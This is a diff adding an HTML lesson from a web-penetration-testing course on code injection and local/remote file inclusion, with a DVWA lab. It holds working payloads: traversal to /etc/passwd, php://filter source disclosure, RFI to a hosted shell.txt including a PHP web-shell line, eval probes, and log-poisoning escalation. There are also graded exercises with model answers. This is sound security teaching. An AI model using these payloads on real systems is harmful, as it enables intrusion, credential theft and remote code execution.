@@ -1,0 +1,321 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>7.6 · WSTG-INPV-11 · Code injection and file inclusion</title>
+<link rel="stylesheet" href="../../assets/course.css">
+</head>
+<body>
+<main>
+
+<nav class="topnav">
+  <a href="../../index.html">WSTG course</a>
+  <span>›</span><a href="index.html">Ch 7 · Injection</a>
+  <span>›</span><span>Lesson 7.6</span>
+  <span class="spacer"></span>
+  <a href="../../reference/interview-bank.html">Interview bank</a>
+  <a href="../../reference/wstg-map.html">WSTG map</a>
+</nav>
+
+<p class="kicker">Chapter 7 · Injection · Lesson 7.6 · WSTG-INPV-11</p>
+<h1>Code injection and file inclusion</h1>
+<p class="subtitle">When input is run as code — or names the file that becomes code — the interpreter does the rest.</p>
+<div class="meta">
+  <span><b>Time</b> ~50 min</span>
+  <span><b>You'll be able to</b> spot dynamic-evaluation and file-loading sinks, read source with wrappers, and turn LFI or RFI into code execution</span>
+  <span><b>Primary source</b> <a href="https://wstg.owasp.org/latest/11-Injection/05-Code_Injection/">WSTG Code Injection (latest 11.5)</a> + <a href="https://wstg.owasp.org/latest/11-Injection/05.1-File_Inclusion/">File Inclusion (latest 11.5.1)</a></span>
+</div>
+
+<div class="callout mission">
+  <span class="label">Why this, for you</span>
+  <p><strong>Client VAPTs:</strong> a <code>page=</code> or <code>template=</code> parameter that loads a file is one of the oldest and most rewarding sinks — it reads config files and source, and with one more step (a log or an upload) it becomes code execution. Clients underrate it until you show their <code>/etc/passwd</code> or their app's source in the response.
+  <strong>Interviews:</strong> "What's the difference between LFI and RFI, and how do you escalate LFI to RCE?" is a standard depth question. Wrappers, log poisoning and the PHP session trick are the answers that stand out.
+  <strong>OSCP / engagements:</strong> LFI→RCE via log poisoning or <code>php://filter</code> source disclosure is a staple foothold on the exam and in the field.</p>
+</div>
+
+<div class="panel no-print" style="border-left:3px solid var(--accent);">
+  <h4>First, 60 seconds of recall (5.1, 1.6 &amp; 7.5)</h4>
+  <p class="muted" style="margin-top:0;">Say the answers out loud before reading on.</p>
+  <ol style="margin:0;">
+    <li>In 5.1 you climbed directories with <code>../</code> to read files. What does an <code>include()</code> do that a plain file-read doesn't?</li>
+    <li>From 1.6, why is a <code>?page=</code> or <code>?template=</code> parameter an entry point worth fuzzing?</li>
+    <li>From 7.5, what separates <em>code</em> injection from <em>command</em> injection?</li>
+  </ol>
+  <details><summary>Check yourself</summary>
+    <p>1. <code>include()</code> doesn't just read the file — it <em>executes</em> it in the app's interpreter, so if you can control what's included, you control code. 2. It selects a file or template the server loads — perfect for traversal, wrappers and remote inclusion. 3. Code injection runs code in the app's own language interpreter (PHP <code>eval</code>, Python <code>exec</code>); command injection runs OS commands via a shell.</p>
+  </details>
+</div>
+
+<h2><span class="num">01</span>The key idea: input that becomes code, directly or by reference</h2>
+<p>This lesson joins two closely-related sinks. <strong>Code injection</strong> (INPV-11) is when the application feeds input into a <em>language</em> interpreter — PHP <code>eval()</code>, <code>assert()</code>, <code>preg_replace</code> with the <code>/e</code> modifier, Python <code>exec()</code>, Node <code>Function()</code> — so your input runs as program code. <strong>File inclusion</strong> (INPV-11.1) is the indirect route: a parameter names a file that the app then <em>includes and executes</em>. <strong>Local File Inclusion (LFI)</strong> loads a file already on the server — great for reading <code>/etc/passwd</code>, config and source, and escalatable to code execution through log poisoning, the PHP session file, or an uploaded file. <strong>Remote File Inclusion (RFI)</strong> loads a file from a URL you control, which is instant code execution when the platform allows it. The unifying idea: whether input <em>is</em> the code or just <em>points at</em> the code, the interpreter ends up running something you chose — so your job is to find the sink, prove you control what runs, and show how far it goes.</p>
+
+<h2><span class="num">02</span>Methodology card</h2>
+<p class="muted" style="margin-top:-.3rem;">The standing structure. Walk it on any parameter that loads a file or could be evaluated.</p>
+<div class="method">
+  <div class="mhead">Test for code injection &amp; file inclusion — how to test, in order</div>
+  <div class="mrow first"><div class="mnum">1</div><div class="mtext"><b>Test objective</b>Identify inputs that are evaluated as code or used to select a file the application loads, and determine whether you can read sensitive files, disclose source, or execute code of your choosing on the server.</div></div>
+  <div class="mrow"><div class="mnum">2</div><div class="mtext"><b>Where it lives / identifiers</b>Parameters that name content: <code>page=</code>, <code>file=</code>, <code>template=</code>, <code>lang=</code>, <code>include=</code>, <code>view=</code>, <code>doc=</code>, and any value that ends up in <code>eval</code>/<code>include</code>/<code>require</code>. Tells: a parameter whose value looks like a filename or a path, content that changes wholesale when you change it, and PHP/path fragments in errors. Confirm the language and OS (from 1.7) — PHP enables wrappers; the OS sets the file targets.</div></div>
+  <div class="mrow"><div class="mnum">3</div><div class="mtext"><b>First test case</b>For inclusion, try a traversal to a known file: <code>../../../../etc/passwd</code> (Linux) or <code>..\..\..\windows\win.ini</code> (Windows). For code injection, inject a tiny, side-effect-only expression in the language you suspect — a string concatenation or arithmetic whose result shows in the response, or a benign function call — and watch for evaluation.</div></div>
+  <div class="mrow"><div class="mnum">4</div><div class="mtext"><b>If no signal → escalate</b>Inclusion: use PHP wrappers to read source as base64 (<code>php://filter/convert.base64-encode/resource=…</code>), <code>data://</code> or <code>php://input</code> to inject code, and try RFI with a URL you control. Escalate LFI to RCE by poisoning a file you can write to and then including it — access logs, the PHP session file, an uploaded avatar. Code injection: move from a benign expression to a function that reads a file or runs a command. Defeat filters with encoding, nested traversal, and path/extension tricks.</div></div>
+  <div class="mrow"><div class="mnum">5</div><div class="mtext"><b>Confirm it's real</b>Return the contents of a file you shouldn't see (the root of <code>/etc/passwd</code>, the app's own source), the decoded output of a wrapper, or the result of code you injected (a unique computed value, <code>phpinfo()</code>, or command output via the chain). Tie the proof to the exact parameter value you sent.</div></div>
+  <div class="mrow"><div class="mnum">6</div><div class="mtext"><b>False positives / red herrings</b>A parameter that only ever maps to an allowlisted set (changing it yields a generic "not found", never arbitrary files); path normalisation or <code>basename()</code> stripping your traversal; a WAF blocking <code>../</code> while the app is actually safe; and reflected content that looks like a file but is your echoed input. Prove you read a file you chose, not one the app offered.</div></div>
+  <div class="mrow stop"><div class="mnum">7</div><div class="mtext"><b>When to stop → "not applicable"</b>You've tried traversal (encoded and nested), PHP wrappers, <code>data://</code>/<code>php://input</code>, RFI, and language-appropriate eval payloads — and the parameter only ever resolves within a fixed allowlist with no arbitrary read or execution. Then the sink is constrained; record it as not injectable with the techniques listed.</div></div>
+  <div class="mrow impact"><div class="mnum">8</div><div class="mtext"><b>Business impact</b>Disclosure of credentials, configuration and full source code (which seeds further attacks), and — via RFI, wrappers, or LFI-to-RCE chains — arbitrary code execution and host compromise. Source and config disclosure alone is often a high-severity finding before any execution.</div></div>
+</div>
+
+<h2><span class="num">03</span>One parameter, four doors</h2>
+<p>A single file-loading parameter opens several distinct attacks. Recognising which door a payload opens keeps your testing systematic.</p>
+<table>
+  <thead><tr><th>Door</th><th>Payload shape (as text)</th><th>What you get</th></tr></thead>
+  <tbody>
+    <tr><td><b>LFI — read files</b></td><td><code>../../../../etc/passwd</code></td><td>config, credentials, known files</td></tr>
+    <tr><td><b>LFI — source via wrapper</b></td><td><code>php://filter/convert.base64-encode/resource=index.php</code></td><td>source code (base64), no execution needed</td></tr>
+    <tr><td><b>LFI → RCE</b></td><td>include a poisoned log / session / uploaded file</td><td>code execution from a file you control</td></tr>
+    <tr><td><b>RFI</b></td><td><code>http://you/shell.txt</code></td><td>direct code execution (if allowed)</td></tr>
+    <tr><td><b>Code injection</b></td><td><code>;phpinfo();</code> / <code>__import__('os').system('id')</code></td><td>code runs in the app's interpreter</td></tr>
+  </tbody>
+</table>
+<p class="muted">The <code>php://filter</code> wrapper is the quiet star: it returns the file's source rather than executing it, so you can read the app's own PHP — including DB credentials and the inclusion logic itself — which then tells you exactly how to escalate. Null-byte truncation (<code>%00</code>) was the old way to drop an appended <code>.php</code> extension; it's patched on modern PHP, so reach for wrappers instead.</p>
+
+<div class="diagram panel" style="border:1px solid var(--rule);border-radius:8px;padding:.9rem;">
+<svg viewBox="0 0 640 300" xmlns="http://www.w3.org/2000/svg" font-family="var(--sans)" font-size="12.5" role="img" aria-label="A single page parameter fed into an include statement branches into local file read, source disclosure via wrapper, remote file inclusion, and local-file-to-code-execution">
+  <text x="320" y="20" text-anchor="middle" font-weight="700" fill="var(--accent)">include("pages/" + input) — where the input can go</text>
+
+  <rect x="210" y="34" width="220" height="40" rx="6" fill="var(--accent)" opacity="0.1" stroke="var(--accent)"/>
+  <text x="320" y="52" text-anchor="middle" font-weight="700">?page=[input]</text>
+  <text x="320" y="68" text-anchor="middle" fill="var(--muted)" font-size="10.5">included &amp; executed by the interpreter</text>
+
+  <line x1="320" y1="74" x2="320" y2="92" stroke="var(--muted)"/>
+  <line x1="95" y1="92" x2="545" y2="92" stroke="var(--muted)"/>
+  <line x1="95" y1="92" x2="95" y2="108" stroke="var(--muted)"/>
+  <line x1="245" y1="92" x2="245" y2="108" stroke="var(--muted)"/>
+  <line x1="395" y1="92" x2="395" y2="108" stroke="var(--muted)"/>
+  <line x1="545" y1="92" x2="545" y2="108" stroke="var(--muted)"/>
+
+  <g>
+    <rect x="30" y="108" width="130" height="64" rx="6" fill="none" stroke="var(--rule)"/>
+    <text x="95" y="128" text-anchor="middle" font-weight="700" font-size="11.5">LFI read</text>
+    <text x="95" y="145" text-anchor="middle" fill="var(--muted)" font-size="9.5">../../etc/passwd</text>
+    <text x="95" y="160" text-anchor="middle" fill="var(--muted)" font-size="9.5">files &amp; config</text>
+  </g>
+  <g>
+    <rect x="180" y="108" width="130" height="64" rx="6" fill="none" stroke="var(--rule)"/>
+    <text x="245" y="128" text-anchor="middle" font-weight="700" font-size="11.5">php://filter</text>
+    <text x="245" y="145" text-anchor="middle" fill="var(--muted)" font-size="9.5">base64 source</text>
+    <text x="245" y="160" text-anchor="middle" fill="var(--muted)" font-size="9.5">no execution</text>
+  </g>
+  <g>
+    <rect x="330" y="108" width="130" height="64" rx="6" fill="none" stroke="var(--accent)" opacity="0.7"/>
+    <text x="395" y="128" text-anchor="middle" font-weight="700" font-size="11.5">RFI</text>
+    <text x="395" y="145" text-anchor="middle" fill="var(--muted)" font-size="9.5">http://you/shell</text>
+    <text x="395" y="160" text-anchor="middle" fill="var(--muted)" font-size="9.5">direct RCE</text>
+  </g>
+  <g>
+    <rect x="480" y="108" width="130" height="64" rx="6" fill="var(--accent)" opacity="0.12" stroke="var(--accent)"/>
+    <text x="545" y="128" text-anchor="middle" font-weight="700" font-size="11.5">LFI → RCE</text>
+    <text x="545" y="145" text-anchor="middle" fill="var(--muted)" font-size="9.5">poison a log /</text>
+    <text x="545" y="160" text-anchor="middle" fill="var(--muted)" font-size="9.5">session, include it</text>
+  </g>
+
+  <rect x="30" y="196" width="580" height="44" rx="6" fill="var(--rule)" opacity="0.18" stroke="var(--rule)"/>
+  <text x="320" y="216" text-anchor="middle" font-weight="700">Read first, then escalate</text>
+  <text x="320" y="233" text-anchor="middle" fill="var(--muted)" font-size="11">source via wrapper reveals the inclusion logic — which tells you exactly which door leads to RCE</text>
+
+  <rect x="30" y="250" width="580" height="34" rx="6" fill="none" stroke="var(--accent)"/>
+  <text x="320" y="271" text-anchor="middle" fill="var(--muted)" font-size="11">Code injection skips the file: input is evaluated directly — <tspan font-family="var(--mono)">;phpinfo();</tspan> / <tspan font-family="var(--mono)">__import__('os').system('id')</tspan></text>
+</svg>
+</div>
+
+<h2><span class="num">04</span>Hands-on — LFI and RFI in DVWA</h2>
+<div class="callout ask"><span class="label">Where to run this (Windows + WSL)</span><p>Use <strong>DVWA</strong> (Juice Shop has no PHP inclusion sink). In <code>wsl</code>: <code>docker run --rm -it -p 8080:80 vulnerables/web-dvwa</code>, log in <code>admin / password</code>, reset the DB, set <em>DVWA Security</em> to <em>Low</em>, open <em>File Inclusion</em>. The page uses <code>?page=</code> to include a file — a real LFI/RFI sink. Drive it from the URL bar or with <code>curl.exe</code> plus your <code>PHPSESSID</code> cookie.</p></div>
+
+<ol class="steps">
+  <li><b>Baseline the include parameter</b>
+<pre><code><span class="c"># the normal link loads an allowed page; note what a valid value returns</span>
+curl.exe -s "http://localhost:8080/vulnerabilities/fi/?page=include.php" -H "Cookie: PHPSESSID=&lt;id&gt;; security=low"</code></pre>
+<p class="explain">Confirm the parameter selects a file the server loads. Knowing the normal output means you'll recognise the moment the response becomes a <em>different</em> file's contents — the whole signal for inclusion testing.</p></li>
+
+  <li><b>Local file read via traversal (beat 3)</b>
+<pre><code><span class="c"># climb out of the pages directory to a file you can verify exists</span>
+curl.exe -s "http://localhost:8080/vulnerabilities/fi/?page=../../../../../../etc/passwd" -H "Cookie: PHPSESSID=&lt;id&gt;; security=low"</code></pre>
+<p class="explain">Enough <code>../</code> sequences climb to the filesystem root, and <code>/etc/passwd</code> is the classic proof file — readable, recognisable, harmless. Seeing its <code>root:x:0:0:</code> line in the response confirms Local File Inclusion. Add more <code>../</code> than you think you need; extra ones are harmless.</p></li>
+
+  <li><b>Disclose source with the PHP filter wrapper (beat 4)</b>
+<pre><code><span class="c"># php://filter returns the file's SOURCE (base64) instead of executing it</span>
+curl.exe -s "http://localhost:8080/vulnerabilities/fi/?page=php://filter/convert.base64-encode/resource=../../../../../../var/www/html/config/config.inc.php" -H "Cookie: PHPSESSID=&lt;id&gt;; security=low"</code></pre>
+<p class="explain">A PHP include normally <em>runs</em> a <code>.php</code> file, so you'd never see its source. The <code>convert.base64-encode</code> filter encodes it first, so the raw source comes back base64 — decode it and you have the app's config, including database credentials. Reading source is often the highest-value outcome before any code execution.</p></li>
+
+  <li><b>Remote file inclusion → code execution</b>
+<pre><code><span class="c"># host a file containing PHP on a server you control, then make DVWA include it</span>
+curl.exe -s "http://localhost:8080/vulnerabilities/fi/?page=http://&lt;your-ip&gt;/shell.txt" -H "Cookie: PHPSESSID=&lt;id&gt;; security=low"</code></pre>
+<p class="explain">If <code>allow_url_include</code> is on (DVWA Low enables it), the app fetches your URL and executes its PHP in its own interpreter — instant RCE. Put <code>&lt;?php system($_GET['c']); ?&gt;</code> in <code>shell.txt</code> and you have a command channel. RFI is rarer than LFI on modern configs, which is why LFI-to-RCE via log/session poisoning is the fallback.</p></li>
+
+  <li><b>Recognise the code-injection variant</b>
+<pre><code><span class="c"># code injection skips the file: input is evaluated directly by the interpreter.</span>
+<span class="c"># e.g. a PHP eval($_GET['calc']) sink — a benign expression proves evaluation:</span>
+curl.exe -s "http://localhost:8080/some-eval-endpoint?calc=phpinfo()"</code></pre>
+<p class="explain">Where inclusion points at code, code injection <em>is</em> the code. A sink like <code>eval()</code>, <code>assert()</code>, or Python <code>exec()</code> runs your expression straight away — a benign <code>7*7</code> that returns <code>49</code>, or <code>phpinfo()</code>, proves it before you reach for <code>system()</code>. Same stop-and-confirm discipline; the interpreter is the app's language, not the OS shell.</p></li>
+
+  <li><b>Apply the stop rule</b>
+<p class="explain" style="font-family:var(--sans);">On DVWA Low every door opened — LFI read, source via wrapper, and RFI to RCE — so you have a critical finding with source disclosure and code execution. On a real target, if the parameter only ever resolved inside a fixed allowlist, traversal was normalised away, wrappers were disabled and RFI was off, you'd record it as a constrained loader. List exactly which techniques you tried either way.</p></li>
+</ol>
+
+<h2><span class="num">05</span>Practice — write the inclusion payloads</h2>
+<div class="exercise panel" data-exercise>
+  <div class="task" data-model="../../../../../../etc/passwd">
+    <p class="task-text"><b>1.</b> Write a Local File Inclusion payload to read a known Linux file.</p>
+    <script type="application/json" class="checks">
+      [ {"re":"\\.\\./|\\.\\.\\\\", "ok":"Uses directory-traversal sequences", "miss":"Climb directories with ../"},
+        {"re":"etc/passwd|win\\.ini|boot\\.ini|hosts", "ok":"Targets a verifiable file", "miss":"Point at a known file like /etc/passwd"},
+        {"re":"passwd|ini|hosts", "ok":"Names the file", "miss":"Name the target file"} ]
+    </script>
+    <p class="model-note">Add more <code>../</code> than you think you need — once you're at <code>/</code>, extra ones are ignored.</p>
+  </div>
+  <div class="task" data-model="php://filter/convert.base64-encode/resource=index.php">
+    <p class="task-text"><b>2.</b> Write a wrapper payload that discloses a PHP file's <em>source</em> instead of executing it.</p>
+    <script type="application/json" class="checks">
+      [ {"re":"php://filter", "ok":"Uses the php://filter wrapper", "miss":"Use the php://filter wrapper"},
+        {"re":"base64|convert\\.", "ok":"Encodes the source so it isn't executed", "miss":"Add convert.base64-encode"},
+        {"re":"resource=", "ok":"Names the file to read", "miss":"Point resource= at the target file"} ]
+    </script>
+    <p class="model-note">The base64 output decodes to the raw PHP — config and DB credentials included.</p>
+  </div>
+  <div class="task" data-model="http://attacker.example/shell.txt">
+    <p class="task-text"><b>3.</b> Write a Remote File Inclusion payload pointing at a file you host.</p>
+    <script type="application/json" class="checks">
+      [ {"re":"https?://", "ok":"Uses a remote URL", "miss":"Use an http(s):// URL for RFI"},
+        {"re":"[a-z0-9-]+\\.[a-z]+", "ok":"Points at a host you control", "miss":"Name a host you can serve files from"},
+        {"re":"\\.txt|\\.php|shell|payload", "ok":"References your payload file", "miss":"Reference the file you're hosting"} ]
+    </script>
+    <p class="model-note">Serve PHP in a <code>.txt</code> so your own server doesn't execute it — the target's interpreter runs it instead.</p>
+  </div>
+</div>
+
+<h2><span class="num">06</span>Recall check</h2>
+<div class="quiz panel" data-quiz>
+  <div class="q" data-answer="2">
+    <p class="q-text">1. Why is controlling an <code>include()</code> parameter worse than a plain file-read?</p>
+    <ol class="q-options">
+      <li>It uses more server memory</li>
+      <li><code>include()</code> executes the file in the app's interpreter, so controlling it can mean code execution</li>
+      <li>It always returns the file as a download</li>
+      <li>It disables the site's caching</li>
+    </ol>
+    <div class="q-explain">A read gives you contents; an include <em>runs</em> the file. If you can point it at code you control, you execute code — that's the LFI/RFI-to-RCE path.</div>
+  </div>
+  <div class="q" data-answer="4">
+    <p class="q-text">2. What's the difference between LFI and RFI?</p>
+    <ol class="q-options">
+      <li>LFI needs HTTPS; RFI needs HTTP</li>
+      <li>LFI is for images; RFI is for scripts</li>
+      <li>There is no difference</li>
+      <li>LFI includes a file already on the server; RFI includes one from a URL you control</li>
+    </ol>
+    <div class="q-explain">Local vs remote is about <em>where</em> the included file lives. RFI is direct RCE when allowed; LFI often needs a poisoning step to reach execution.</div>
+  </div>
+  <div class="q" data-answer="1">
+    <p class="q-text">3. The app includes <code>.php</code> files so you can't see their source. Which payload reads it anyway?</p>
+    <ol class="q-options">
+      <li><code>php://filter/convert.base64-encode/resource=file.php</code></li>
+      <li><code>../../../../etc/passwd</code></li>
+      <li><code>&lt;script&gt;alert(1)&lt;/script&gt;</code></li>
+      <li><code>' OR 1=1-- </code></li>
+    </ol>
+    <div class="q-explain">The base64 filter encodes the file before output, so PHP returns the source rather than executing it — revealing config, credentials and the inclusion logic.</div>
+  </div>
+  <div class="q" data-answer="3">
+    <p class="q-text">4. How do you escalate an LFI (read-only) to code execution when RFI is disabled?</p>
+    <ol class="q-options">
+      <li>Send the request 1000 times</li>
+      <li>Switch to HTTPS</li>
+      <li>Poison a file you can write to — a log, the PHP session, an upload — then include it</li>
+      <li>You can't; LFI is always read-only</li>
+    </ol>
+    <div class="q-explain">If you can get attacker-controlled PHP into a file on disk (access log, session file, uploaded avatar) and then include it, the interpreter executes it — LFI becomes RCE.</div>
+  </div>
+  <div class="q" data-answer="2">
+    <p class="q-text">5. Changing the <code>page=</code> value only ever yields a generic "not found", never arbitrary files. What's the likely cause?</p>
+    <ol class="q-options">
+      <li>The server has crashed</li>
+      <li>The parameter maps to a fixed allowlist, so it isn't a true inclusion sink</li>
+      <li>You must base64-encode every value</li>
+      <li>RFI is enabled but LFI isn't</li>
+    </ol>
+    <div class="q-explain">If the value only ever resolves within a controlled set and never reads files you choose, that's the safe design — a false positive to rule out before claiming inclusion.</div>
+  </div>
+  <div class="q" data-answer="1">
+    <p class="q-text">6. <span class="muted">(from 5.1)</span> How does file inclusion build on the directory traversal you learned in Authorization?</p>
+    <ol class="q-options">
+      <li>Traversal lets you reach the file; inclusion then executes it, so the same <code>../</code> reaches further</li>
+      <li>They are unrelated techniques</li>
+      <li>Inclusion replaces traversal entirely</li>
+      <li>Traversal only works on Windows, inclusion only on Linux</li>
+    </ol>
+    <div class="q-explain">Traversal gets you to arbitrary paths; when the sink is an <code>include()</code> rather than a read, reaching the file also means running it — a straight escalation of the same primitive.</div>
+  </div>
+  <div class="q" data-answer="4">
+    <p class="q-text">7. <span class="muted">(from 1.6)</span> Why fuzz parameters named <code>page</code>, <code>template</code>, <code>lang</code> and <code>view</code> specifically?</p>
+    <ol class="q-options">
+      <li>They are required by the HTTP spec</li>
+      <li>They only ever hold numbers</li>
+      <li>They are always safe by design</li>
+      <li>Their names signal that the server loads a file or template chosen by their value</li>
+    </ol>
+    <div class="q-explain">Entry-point mapping from 1.6 flags these as content selectors — exactly the inputs that reach an include/template loader and are worth traversal and wrapper tests.</div>
+  </div>
+</div>
+
+<h2><span class="num">07</span>Interview drill — the five angles</h2>
+<p class="muted" style="margin-top:-.3rem;">Say each answer out loud. The green line is what you deliver in the room.</p>
+
+<div class="ivq"><span class="ivt">A · Concept</span>
+  <p class="ivqq">What is the difference between code injection and file inclusion?</p>
+  <p class="ivsay">"Code injection feeds my input straight into a language interpreter — PHP <code>eval</code>, Python <code>exec</code> — so it runs as program code. File inclusion is indirect: a parameter names a file the app <em>includes and executes</em>. Local inclusion loads a file already on the server; remote inclusion loads one from a URL I control. Both end with the interpreter running something I chose — directly, or by reference."</p>
+</div>
+<div class="ivq"><span class="ivt">B · Methodology</span>
+  <p class="ivqq">How do you test a <code>?page=</code> parameter?</p>
+  <p class="ivsay">"I baseline a valid value, then try a traversal to a known file like <code>/etc/passwd</code> to prove LFI. If it's PHP I pull source with <code>php://filter</code> base64, which reveals the inclusion logic and credentials. I test RFI with a URL I host, and if only LFI works I escalate by poisoning a writable file — a log, the session file, an upload — and including it. For an eval-style sink I confirm with a benign expression first, then show impact. Throughout I confirm by reading a file or running code I chose, not one the app offered."</p>
+</div>
+<div class="ivq"><span class="ivt disc">C · Discriminator</span>
+  <p class="ivqq">A <code>page=</code> parameter changes the content, but you can't read arbitrary files. Vulnerable or not?</p>
+  <p class="ivsay">"Probably not a true inclusion sink. If every value I try only resolves inside a fixed allowlist — valid names work, everything else gives a generic not-found, and traversal is normalised or <code>basename()</code>'d away — then the parameter is a controlled selector, not arbitrary inclusion. I prove the negative by trying traversal, wrappers, encodings and RFI; only after all fail do I call it safe. The discriminator is: can I read a file <em>I</em> chose, or only ones the app offers?"</p>
+</div>
+<div class="ivq"><span class="ivt">D · Remediation</span>
+  <p class="ivqq">How is file inclusion fixed properly?</p>
+  <p class="ivsay">"Don't let user input select a file path at all — map an identifier to a server-side allowlist of permitted files, so the input is a key, never a path. If a path is unavoidable, canonicalise and verify it stays within an intended base directory, and disable dangerous features: <code>allow_url_include</code> off for RFI, PHP wrappers restricted. For code injection, remove the dynamic <code>eval</code>/<code>include</code> of user data entirely. Least-privilege and sandboxing limit the damage of anything that slips through."</p>
+</div>
+<div class="ivq"><span class="ivt">E · Scenario</span>
+  <p class="ivqq">You have LFI and read the app's source via <code>php://filter</code>, but RFI is off. Next steps to RCE?</p>
+  <p class="ivsay">"I read the source to find a file I can influence. Classic routes: poison the web server access log by putting PHP in my <code>User-Agent</code>, then include the log; write PHP into the session file by controlling a stored value, then include the session path; or use a file-upload feature to drop a payload and include it. The source disclosure often hands me the exact paths and session config I need, so I turn read-only LFI into reliable code execution."</p>
+</div>
+
+<p class="muted">These are saved in the growing <a href="../../reference/interview-bank.html#injection">interview bank</a> too.</p>
+
+<div class="callout ask">
+  <span class="label">Ask your teacher</span>
+  <p>Run steps 2–3 on DVWA and paste the <code>/etc/passwd</code> output and a decoded <code>php://filter</code> result. We'll talk through turning that source disclosure into an LFI-to-RCE chain via log poisoning, and how to rate "source code and credential disclosure" versus "remote code execution" in the TCS template.</p>
+</div>
+
+<div class="callout">
+  <span class="label">Primary source: read this next</span>
+  <p><a href="https://wstg.owasp.org/latest/11-Injection/05-Code_Injection/">WSTG — Testing for Code Injection</a> (latest 11.5) and <a href="https://wstg.owasp.org/latest/11-Injection/05.1-File_Inclusion/">Testing for File Inclusion</a> (latest 11.5.1). ~12 minutes. The File Inclusion page's LFI/RFI and wrapper sections map onto the four-doors table; the Code Injection page covers the direct <code>eval</code> sinks. <span class="muted">(The "latest" guide numbers Code Injection as 05 and File Inclusion as 05.1.)</span></p>
+</div>
+
+<div class="callout">
+  <span class="label">Practice labs</span>
+  <p class="practice" style="margin:.25rem 0;"><span class="plabel">PortSwigger</span> <a href="https://portswigger.net/web-security/file-path-traversal/lab-simple">File path traversal, simple case</a> <span class="lvl lvl-A">Apprentice</span> &nbsp;·&nbsp; <a href="https://portswigger.net/web-security/file-path-traversal/lab-superfluous-url-decode">Traversal sequences stripped with superfluous URL-decode</a> <span class="lvl lvl-P">Practitioner</span></p>
+  <p class="practice thm" style="margin:.25rem 0;"><span class="plabel">TryHackMe</span> <a href="https://tryhackme.com/room/lofi">Lo-Fi</a> <span class="tier tier-F">Free</span> &nbsp;·&nbsp; <a href="https://tryhackme.com/room/fileinc">File Inclusion</a> <span class="tier tier-P">Premium</span></p>
+  <p class="muted" style="margin:.4rem 0 0;">TryHackMe rooms marked Free / Premium; a PortSwigger lab needs a free Academy account.</p>
+</div>
+
+<div class="next">
+  <a href="0005-command-injection.html">← 7.5 · Command injection</a>
+  <a href="0007-server-side-template-injection.html">Next: 7.7 · Server-side template injection →</a>
+</div>
+
+</main>
+<script src="../../assets/quiz.js"></script>
+<script src="../../assets/exercise.js"></script>
+</body>
+</html>
